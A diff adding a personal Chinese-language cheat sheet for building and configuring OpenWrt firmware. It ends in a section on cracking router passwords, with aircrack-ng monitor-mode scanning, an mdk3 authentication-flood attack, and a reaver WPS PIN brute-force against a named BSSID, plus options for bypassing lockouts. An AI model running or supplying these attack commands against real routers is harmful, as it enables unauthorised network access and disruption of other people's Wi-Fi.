@@ -1,0 +1,121 @@
+	修改ubuntu源
+	apt-get update && apt-get upgrade
+	apt-get install git gcc g++ binutils patch bzip2 flex bison make autoconf gettext texinfo unzip sharutils subversion libncurses5-dev ncurses-term zlib1g-dev wget curl gawk python3.6 openssh-server net-tools vim inetutils-ping
+	git clone git://github.com/openwrt/openwrt.git
+	git fetch
+	git branch -a
+	git tag
+	git checkout master 
+	git checkout -b openwrt-19.07 origin/openwrt-19.07
+	./scripts/feeds update -a
+	./scripts/feeds install -a
+	./scripts/feeds uninstall -a
+	export FORCE_UNSAFE_CONFIGURE=1 && source /etc/profile
+	make menuconfig && make V=s
+	make distclean
+	make kernel_menuconfig
+
+修改源码 vi feeds.conf.default
+	src-git packages https://github.com/openwrt/packages.git
+	src-git luci https://github.com/openwrt/luci.git
+	src-git routing https://github.com/openwrt-routing/packages.git
+	src-git telephony https://github.com/openwrt/telephony.git
+	src-git management https://github.com/openwrt-management/packages.git
+
+sshd 配置 /etc/ssh/sshd_config
+
+目标设置 Target System -> Ralink RT288x/RT3xxx
+目标设置 Subtarget -> MT6720a based boards
+设备树： /target/linux/ramips/dts/MT7620a.dts
+源码路： 
+驱动编译： make package/kernel/xxxx/compile  路径：bin/ramips/packages/base/kmod-xxx.ipk
+安装驱动： opkg install kmod-xxx.ipk  然后 insmod[.ko] rmmod or modprobe
+驱动列表： cat /proc/devices
+编译应用： make package/xxxx/compile  路径：bin/ramips/packages/base/xxx.ipk
+安装应用： opkg install xxx.ipk --force-checksum[强制安装]
+升级固件   sysupgrade xxx.tar  或者按住复位键+电源开关 闪烁橙色 之后通过LAN口连接TFTP 192.168.1.1来进行xxx.img升级
+
+安装LUCI中文界面 opkg install luci luci-i18n-base-zh-cn
+
+# Build mac80211_hwsim as part of kernel configuration
+
+# Load the module  iw 无线网配置工具
+	modprobe mac80211_hwsim
+
+# Run hostapd (AP) for wlan0 软件AP主机模式
+	hostapd hostapd.conf
+
+# Run wpa_supplicant (station) for wlan1 wpa_supplicant连接工具 wpa_cli进行配置
+	wpa_supplicant -Dnl80211 -iwlan1 -c wpa_supplicant.conf
+
+低版本automake错误
+https://git.openwrt.org/?p=openwrt/openwrt.git;a=blob;f=tools/automake/patches/010-automake-port-to-Perl-5.22-and-later.patch;h=31b9273d547145e5ecbeaef20a1e82cc9292fdc2;hb=92c80f38cff3c20388f9ac13d5196f2745aeaf77
+
+
+查看系统日志 logread
+自动启动脚本 
+创建 /etc/init.d/xxx
+执行 /etc/init.d/xxx enable
+screen 后台运行 
+screen -dmS player
+screen -S player -p 0 -X stuff "upnp_player \n"
+screen -S player -p 0 -X stuff "sleep 10 && upnp_player \n"
+screen -ls
+
+
+路由器密码破解
+安装airmon-ng、aircrack-ng、reaver、screen等相关软件
+opkg install airmon-ng aircrack-ng reaver screen usbutils pciutils
+
+airmon-ng //查看无线网卡信息
+airmon-ng start wlanx //网卡进入监听模式 stop 停止
+airodump-ng mon0//扫描WiFi ctrl+c结束扫描
+wash -i mon0 -C//查看WiFi信息
+
+
+mdk3 mon0 a -a mac//用mdk3 做身份验证攻击（被pin死的路由器的mac）
+
+screen 命令
+	screen -ls//显示所有窗口
+	screen -S name//创建一个窗口
+	exit //退出
+	ctrl+a+d//退出当前窗口，程序后台运行。wifi
+	screen -r id//恢复窗口
+	screen -wipe//清除该会话
+
+reaver -i mon0 -a -S -v -b 00:B0:0C:43:A6:18 -d 0
+
+reaver必须参数：
+	-i 监控接口，例如-i mon0
+	-b 无线AP的MAC，例如-b 00:90:4C:C1:AC:21
+	可选参数：
+	-m [mac]本机的MAC
+	-e [ssid]指定目标AP的SSID（wifi名字）
+	-f 锁定频道
+	-c [1-14]指定目标AP的信道（意味着-f），如果不指定会逐个信道去尝试
+	-o [file]输出日志文件到某处
+	-s [file]保存/恢复进度
+	-C [command]在恢复进度前执行某个命令
+	-D 开启守护进程后台运行
+	-a 自动优化目标AP的参数
+	-v 显示详细信息
+	-vv 显示更详细的信息。一般-v够用，-vv信息太多刷屏了
+	高级选项：
+	==常用高级选项==
+	-p [pin]这个选项很有用，当我们知道前四位或者全八位pin的时候，我们就可以用这个参数去加速/验证密码
+	-S 使用最小的DH keys提高破解速度
+	-l [n]如果目标路由器被锁死lock的话，等待[n]秒之后再继续。不加参数默认为秒。
+	-d [n]在每次pin之间设置延迟n秒。有些路由pin太频繁的话会锁死，所以这个选项有时候还是很有用的。不加参数默认为[1]秒
+	-x [n]在连续尝试同一个pin失败10次的时候，等待多少秒之后才重新继续
+	 
+	==其他高级选项==
+	-w 模仿Win7的设备进行连接，默认关闭
+	-g [n]最多尝试n次pin之后就退出程序。
+	-r [x:y]每进行x个pin之后暂停y秒
+	-t [n]设置接收超时时间，默认为5秒
+	-T [n]设置M5 / M7的超时时间，默认为0.2秒
+	-A 不连接路由器，由第三方程序来完成
+	-L 忽略目标路由器被锁死
+	-E 每当收到EAP FAIL包的时候终结WPS会话
+	-N 当接收了额外的数据包的时候不要发送NACK信息，如果一直pin不动，尝试加-N参数。
+	-n 目标路由器一直发送NACK包（自动）
